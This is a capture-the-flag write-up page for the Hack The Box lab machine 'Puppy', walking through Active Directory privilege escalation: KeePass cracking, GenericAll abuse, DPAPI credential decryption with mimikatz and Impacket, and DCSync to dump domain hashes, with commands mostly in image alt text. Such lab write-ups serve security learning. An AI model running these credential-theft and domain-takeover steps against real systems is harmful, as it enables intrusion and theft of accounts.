@@ -1,0 +1,164 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Puppy - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Puppy, a medium Hack The Box machine: a KeePass database, GenericAll over a user, and DPAPI credentials that lead to DCSync.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Puppy</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2025-08-28">August 28, 2025</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>15 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">KeePass</span>
+                <span class="writeup-tag">GenericAll</span>
+                <span class="writeup-tag">DPAPI</span>
+                <span class="writeup-tag">DCSync</span>
+                <span class="writeup-tag">NFS</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/puppy/puppy.png" alt="Puppy" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+<h2 id="recon">Reconnaissance</h2>
+<p>Puppy is a domain controller that also exposes NFS. We start with <code>levi.james</code> / <code>KingofAkron2025!</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/01.png" alt="» nmap -p53,88,111,135,139,389,445,464,593,636,2049,3260,3268,3269,5985,9389,63732,63768 -" width="1390" height="952" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/02.png" alt="El puerto 3260 es el puerto TCP predeterminado que utiiza el servicio de destino del proto" width="784" height="512" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/03.png" alt="Todo Imigenes Noticias Videos Maps Videoscortos Libros Ms + Herramientas ~" width="1036" height="471" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/04.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2025-08-28 16:39 EDT" width="1011" height="680" loading="lazy" decoding="async"></figure>
+<p>SMB and user enumeration first. No AS-REP targets:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/05.png" alt="smbmap -H 10.10.11.70 -u levi.james -p &#x27;KingofAkron2025!&#x27;" width="1174" height="305" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/06.png" alt="* Windows Server 2022 Build 20348 x64 (name:DC) (domain:PUPPY.HTB) (signing:True) (SMBvi" width="1803" height="386" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/07.png" alt="/root/.pyenv/versions/3.12.11/1ib/python3.12/site-packages/impacket/version.py:12: UserWar" width="1918" height="480" loading="lazy" decoding="async"></figure>
+<p>NFS is exported, so we list the mounts:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/08.png" alt="@) B=/home/lordvortex/Academia/maquinas/maquina/content  &amp; D took E2m 14s D v" width="937" height="201" loading="lazy" decoding="async"></figure>
+<p>ldapdomaindump and BloodHound give us the domain layout and the ACLs:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/09.png" alt=") ldapdomaindump -u &#x27;PUPPY.HTB\levi.james&#x27; -p &#x27;KingofAkron2025!&#x27; puppy.htb" width="1145" height="260" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/10.png" alt="(S::)‘:;‘j ﬂ;’:m (S::,l:,l;‘j B&#x27;;&#x27;m steph.cooper_adm  Administrators ﬁ ?ggggg gg’;;/ig O" width="1293" height="497" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/11.png" alt="WARNING: Failed to get Kerberos TGT. Falling back to NTLM authentication. Error: Kerberos" width="1529" height="521" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/12.png" alt="HR@PUPPY.HTB" width="690" height="654" loading="lazy" decoding="async"></figure>
+
+<h2 id="dev">Joining DEVELOPERS and the KeePass database</h2>
+<p>Levi is in HR, and HR has GenericWrite over the DEVELOPERS group. Adding ourselves gives access to the DEV share:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/13.png" alt="net rpc group addmem DEVELOPERS levi.james -U PUPPY.HTB/levi.james%&#x27;KingofAkron2025!" width="1160" height="271" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/14.png" alt="smbmap -H 10.10.11.70 -u levi.james -p &#x27;KingofAkron2025!&#x27;" width="1128" height="337" loading="lazy" decoding="async"></figure>
+<p>Inside is a KeePass database, <code>recovery.kdbx</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/15.png" alt="smbclient \\\\10.10.11.70\\DEV\\ --user PUPPY/levi.james%&#x27;KingofAkron2025!" width="846" height="298" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/16.png" alt=".rw-r--r-- root root 107 B Thu Aug 28 16:45:27 2025 Jusers" width="773" height="124" loading="lazy" decoding="async"></figure>
+<p>The KeePass version is old, but the real problem was our john: after updating it, the master password cracks:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/17.png" alt="! recovery.kdbx : File version &#x27;40000&#x27; is currently not supported!" width="838" height="164" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/18.png" alt="recovery:$keepass$x4x37*ef636ddf*67108864*19*4*xbf70d9925723ccf623575d62e4c4fh590a2b2ba323" width="1574" height="320" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/19.png" alt="./john /home/lordvortex/Academia/méquinas/maquina/content/hash db --wordlist=/usr/share/" width="1216" height="452" loading="lazy" decoding="async"></figure>
+<p>The database is a password goldmine:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/20.png" alt="§ ANTONY C. EDWARDS." width="1394" height="809" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/21.png" alt="Jamie S. Williams  Jamie S. Williams  jamie.williams" width="842" height="113" loading="lazy" decoding="async"></figure>
+
+<h2 id="ant">ant.edwards and adam.silver</h2>
+<p>We validate the recovered credentials and find which ones are useful:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/22.png" alt="SMB 10.10.11.70 445 DC * Windows Server 2022 Build 20348 x64 (name:DC) (domain:PUPPY.HTB" width="1601" height="190" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/23.png" alt="SMB 10.10.11.70 445 DC * Windows Server 2022 Build 20348 x64 (name:DC) (domain:PUPPY.HTB" width="1572" height="171" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/24.png" alt="iC.PUPPY.HTB" width="1073" height="144" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/25.png" alt="SMB 10.10.11.70 445 DC * Windows Server 2022 Build 20348 x64 (name:DC) (domain:PUPPY.HTB" width="1537" height="572" loading="lazy" decoding="async"></figure>
+<p>ant.edwards works, and has <strong>GenericAll</strong> over adam.silver. Shadow Credentials is the cleanest abuse, and we pin it to LDAP to avoid LDAPS issues:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/26.png" alt="certipy shadow auto -dc-ip 10.10.11.70 -u ant.edwards@puppy.htb -account &#x27;adam.silver&#x27; -" width="1514" height="483" loading="lazy" decoding="async"></figure>
+<p>That path keeps failing, so we reset adam.silver's password directly:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/27.png" alt="SMB 10.10.11.70 445 DC * Windows Server 2022 Build 20348 x64 (name:DC) (domain:PUPPY.HTB" width="1583" height="456" loading="lazy" decoding="async"></figure>
+<p>The account is disabled, so we enable it with an LDIF:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/28.png" alt="dn: CN=ADAM D. SILVER,CN=USERS,DC=PUPPY,DC=HTB" width="1081" height="412" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/29.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1437" height="332" loading="lazy" decoding="async"></figure>
+<p>Then we log in:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/30.png" alt="LastWriteTime Length Name" width="844" height="524" loading="lazy" decoding="async"></figure>
+
+<h2 id="steph">Backups, steph.cooper and DPAPI</h2>
+<p>adam.silver can read the Backups folder. Buried in a backup is steph.cooper's password:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/31.png" alt="*Evil-WinRM* PS C:\Backups icacls site-backup-2024-12-30.zip" width="968" height="444" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/32.png" alt="UDP" width="935" height="818" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/33.png" alt="drwxr-xr-x root" width="919" height="880" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/34.png" alt="o~ name SAM Name Member of groups ey  Created o" width="932" height="147" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/35.png" alt="SMB 10.10.11.70 445 DC * Windows Server 2022 Build 20348 x64 (name:DC) (domain:PUPPY.HTB" width="1611" height="181" loading="lazy" decoding="async"></figure>
+<p>steph.cooper works over WinRM. She is in the <strong>Network</strong> group, and there is a DeviceHealthAttestation component:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/36.png" alt="PUPPY ADMINS@PUPPY.HTB" width="572" height="172" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/37.png" alt="SeIncreaseWorkingSetPrivilege Increase a process working set Enabled" width="1423" height="544" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/38.png" alt="*Evil-WinRM* PS C:\inetpub\DeviceHealthAttestation\bin 1s" width="703" height="346" loading="lazy" decoding="async"></figure>
+<p>SharpUp checks for cached WinLogon credentials and SAM/SYSTEM backups:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/39.png" alt="Htps:/fieam microsafL com » en-us. - Traduci esta pégina £" width="1058" height="682" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/40.png" alt="However, only the SYSTEM user can view the credentials here: HKEY_LOCAL_MACHINE\SECURITY\C" width="1028" height="218" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/41.png" alt="C:\Windows\System32\config\RegBack\system Found!" width="579" height="119" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/42.png" alt="https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index" width="1152" height="492" loading="lazy" decoding="async"></figure>
+<p>The real loot is in her DPAPI credentials. We get her SID and locate the master key in <code>AppData\Roaming\Microsoft\Protect\&lt;SID&gt;</code>:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/43.png" alt="puppy\steph.cooper S-1-5-21-1487982659-1829050783-2281216199-1107" width="765" height="254" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/44.png" alt="*Evil-WinRM* PS C:\Temp cd C:\Users\steph.cooper\AppData\Roaming\Microsoft\Protect\S-1-5-" width="1463" height="397" loading="lazy" decoding="async"></figure>
+<p>mimikatz decrypts the master key with her password and then the credential blob:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/45.png" alt="*Evil-WinRM* PS C:\Temp .\mimikatz.exe dpapi::cred /in:C:\Users\steph.cooper\AppData\Roa" width="1910" height="911" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/46.png" alt="*Evil-WinRM* PS C:\Temp .\mimikatz.exe dpapi::masterkey /in:C:\Users\steph.cooper\AppDat" width="1895" height="105" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/47.png" alt="ERROR kuhl_m_dpapi_masterkey ; kull_m_dpapi_unprotect_masterkey with_password" width="875" height="219" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/48.png" alt="*Evil-WinRM* PS C:\Temp copy C:\Users\steph.cooper\AppData\Roaming\Microsoft\Protect\S-1" width="1919" height="939" loading="lazy" decoding="async"></figure>
+<p>We copy the protected files to Linux and repeat the process with Impacket, which is cleaner:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/49.png" alt=") impacket-dpapi masterkey -file masterkey blob -password &#x27;ChefSteph2025!&#x27; -sid S-1-5-21-1" width="1536" height="461" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/50.png" alt="impacket-dpapi credential -file credential blob -key 0xd9a570722fbaf7149f9f9d691b0e137b7" width="1904" height="453" loading="lazy" decoding="async"></figure>
+<p>The decrypted credential gives us the final password. steph.cooper also has DCSync rights, so we dump the domain:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/51.png" alt="» secretsdump.py puppy.htb/steph.cooper_adm:&#x27;FivethChipOnItsWay2025!&#x27;@10.10.11.70" width="1870" height="843" loading="lazy" decoding="async"></figure>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/52.png" alt="SMB 10.10.11.70 445 DC * Windows Server 2022 Build 20348 x64 (name:DC) (domain:PUPPY.HTB" width="1524" height="139" loading="lazy" decoding="async"></figure>
+<p>With Administrator's hash we log in:</p>
+<figure class="writeup-image"><img src="assets/images/writeups/puppy/53.png" alt="Warning: Remote path completions is disabled due to ruby limitation: quoting_detection_pro" width="1367" height="328" loading="lazy" decoding="async"></figure>
+
+<h2 id="why">Why DPAPI matters here</h2>
+<p>DPAPI encrypts secrets with keys derived from the user's password, and the user profile contains everything needed to decrypt them once you have that password. Getting a shell as a user is not just file access - their profile is a keyring. That is why steph.cooper's account was worth more than her group memberships suggested.</p>
+
+        </div>
+  </article>
+</body>
+</html>
